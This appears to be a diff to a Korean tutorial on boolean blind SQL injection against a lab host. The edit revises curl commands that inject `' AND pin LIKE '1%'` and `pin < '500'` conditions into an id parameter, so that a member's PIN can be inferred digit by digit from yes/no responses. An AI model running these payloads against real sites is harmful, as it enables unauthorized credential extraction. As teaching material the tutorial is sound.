@@ -20,9 +20,9 @@ $ curl "hood.lab/exists?id=nobody"
 `LIKE`는 모양으로 견줍니다. `%`는 "아무 글자나 몇 개든"입니다. `pin LIKE '1%'`는 "pin이 1로 시작하나?"입니다.
 
 ```bash
-$ curl "hood.lab/exists?id=rookie' AND pin LIKE '1%"
+$ curl -G --data-urlencode "id=rookie' AND pin LIKE '1%" hood.lab/exists
 있는 회원입니다.
-$ curl "hood.lab/exists?id=rookie' AND pin LIKE '7%"
+$ curl -G --data-urlencode "id=rookie' AND pin LIKE '7%" hood.lab/exists
 없는 회원입니다.
 ```
 
@@ -33,7 +33,7 @@ $ curl "hood.lab/exists?id=rookie' AND pin LIKE '7%"
 첫 자리를 알았으면 `'10%`, `'11%`…로 둘째 자리를, 같은 식으로 셋째 자리를 묻습니다. 크기로 물으면 더 빠릅니다.
 
 ```bash
-$ curl "hood.lab/exists?id=rookie' AND pin < '500"
+$ curl -G --data-urlencode "id=rookie' AND pin < '500" hood.lab/exists
 있는 회원입니다.
 ```
 
